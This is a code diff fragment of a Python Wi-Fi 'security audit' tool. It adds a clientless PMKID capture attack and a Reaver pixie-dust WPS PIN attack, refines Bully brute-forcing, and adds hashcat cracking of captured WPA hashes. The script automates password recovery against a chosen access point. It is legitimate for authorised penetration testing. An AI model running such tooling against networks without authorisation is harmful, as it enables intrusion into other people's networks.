+            return 0
+        elif crack_result == 2:
+            console.print()
+            log_err("Compute session aborted - GPU thermal limit reached.")
+            log_info("Allow GPU to cool, then resume with:")
+            log_info(f"  hashcat --session={hashcat_session_name} --restore")
+            ask("Press ENTER to return to the main menu...", "")
+            return 0
+        elif crack_result == 3:
+            log_info(f"Cracking skipped. Hash file: {hc22000_file}")
+            log_info("To crack later:")
+            log_info(f"  hashcat -m {HASHCAT_MODE} -w {HASHCAT_WORKLOAD} '{hc22000_file}' /path/to/wordlist.txt")
+            return 0
+
+        console.print()
+        log_warn(f"Password not found with vector: {attack_vector}")
+        console.print("Options:")
+        console.print("a) Try a different attack vector (reuse same .hc22000)")
+        console.print("x) Exit this attack")
+        retry_choice = ask("Selection [a/x] (Default: a): ", "a").lower()
+        if retry_choice == "a":
+            attack_vector = select_attack_vector()
+            log_info(f"New attack vector: {attack_vector}")
+            if attack_vector in ("A", "D") and not final_wordlist:
+                log_info("New attack requires a wordlist - preparing now.")
+                prepare_wordlist(attack_vector)
+            continue
+        return 0
+
+
+# -----------------------------------------------------------------------------
 # ATTACK: WPS
 # -----------------------------------------------------------------------------
 def attack_wps():
     log_info("Starting WPS scan via 'wash'...")
-    result = subprocess.run(
+    result = run_cmd(
         ["timeout", "--signal=SIGTERM", "15s", "wash", "-i", mon_iface],
         capture_output=True, text=True,
     )
+    target_found = False
+    target_locked = False
     for line in result.stdout.splitlines():
         if target_bssid.upper() in line.upper():
             console.print(line)
+            target_found = True
+            parts = line.split()
+            if len(parts) > 4 and parts[4].strip().lower() in ("yes", "locked"):
+                target_locked = True
+
+    if not target_found:
+        log_warn("Target BSSID was not found in the wash WPS scan.")
+        log_warn("The AP may not have WPS enabled; continuing is unlikely to work.")
+        if ask("Continue anyway? [y/N]: ", "n").lower() not in ("y", "yes"):
+            return
+    elif target_locked:
+        log_warn("wash reports the target may have WPS locked.")
+
+    console.print()
+    console.print("WPS attack method:")
+    console.print("1) Bully (WPS PIN brute force) [default]")
+    console.print("2) Reaver pixie-dust (-K 1, fast offline PIN attack; requires pixiewps)")
+    method = ask("Selection [1/2] (Default 1): ", "1")
+
+    if method == "2":
+        if not shutil.which("reaver"):
+            log_err("reaver not found. Install with: sudo pacman -S reaver")
+            return
+        if not shutil.which("pixiewps"):
+            log_err("pixiewps not found. Install with: sudo pacman -S pixiewps")
+            return
+        log_info("Attempting WPS pixie-dust attack via 'reaver -K 1'...")
+        log_warn("This can still lock WPS on some routers. Press Ctrl+C to abort.")
+        try:
+            result = run_cmd(
+                [
+                    "timeout", "--signal=SIGTERM", "300s",
+                    "reaver", "-i", mon_iface, "-b", target_bssid,
+                    "-c", str(target_ch), "-K", "1", "-vvv",
+                ]
+            )
+            if result.returncode == 124:
+                log_warn("Reaver timed out after 300 seconds.")
+            elif result.returncode != 0:
+                log_warn("Reaver exited with a non-zero status.")
+        except KeyboardInterrupt:
+            log_warn("Reaver was interrupted by user.")
+        return
+
     log_info("Attempting WPS attack via 'bully'...")
     log_warn("This may take a very long time. Press Ctrl+C to abort.")
     try:
-        result = subprocess.run(
+        result = run_cmd(
             ["bully", "-b", target_bssid, "-c", str(target_ch), "-v", "3", "--", mon_iface]
         )
         if result.returncode != 0:
@@ -1621,7 +1948,7 @@ def main():
     console.print("   Arch/Hyprland Wi-Fi Security Audit")
     console.print("   GPU-Accelerated Pipeline Edition")
     console.print("==============================================")
-    console.print(f"Version: 4.0.0 | PID: {os.getpid()}")
+    console.print(f"Version: 4.1.0 | PID: {os.getpid()}")
     console.print()
 
     check_deps()
@@ -1637,12 +1964,13 @@ def main():
         while True:
             console.print()
             console.print("Select Attack Vector:")
-            console.print("1) WPA Handshake Capture + GPU Crack  [hcxpcapngtool -> hashcat -m 22000]")
-            console.print("2) WPS Attack (Bully)")
-            console.print("3) Rescan Targets")
-            console.print("4) Exit")
+            console.print("1) WPA Handshake Capture + GPU Crack  [airodump -> hcxpcapngtool -> hashcat -m 22000]")
+            console.print("2) PMKID Capture (clientless) + GPU Crack  [hcxdumptool -> hcxpcapngtool -> hashcat]")
+            console.print("3) WPS Attack (Bully / Reaver pixie-dust)")
+            console.print("4) Rescan Targets")
+            console.print("5) Exit")
 
-            attack_choice = input("Choice [1]: ").strip() or "1"
+            attack_choice = ask("Choice [1]: ", "1")
 
             if attack_choice == "1":
                 result = attack_wpa_handshake_gpu()
@@ -1651,13 +1979,16 @@ def main():
                     should_rescan = True
                 break
             elif attack_choice == "2":
-                attack_wps()
+                attack_pmkid_gpu()
                 break
             elif attack_choice == "3":
+                attack_wps()
+                break
+            elif attack_choice == "4":
                 log_info("Restarting scan...")
                 should_rescan = True
                 break
-            elif attack_choice == "4":
+            elif attack_choice == "5":
                 log_info("Exiting.")
                 sys.exit(0)
             else:
@@ -1668,7 +1999,7 @@ def main():
         break
 
     console.print()
-    input("Press ENTER to cleanup and exit...")
+    ask("Press ENTER to cleanup and exit...", "")
 
 
 if __name__ == "__main__":
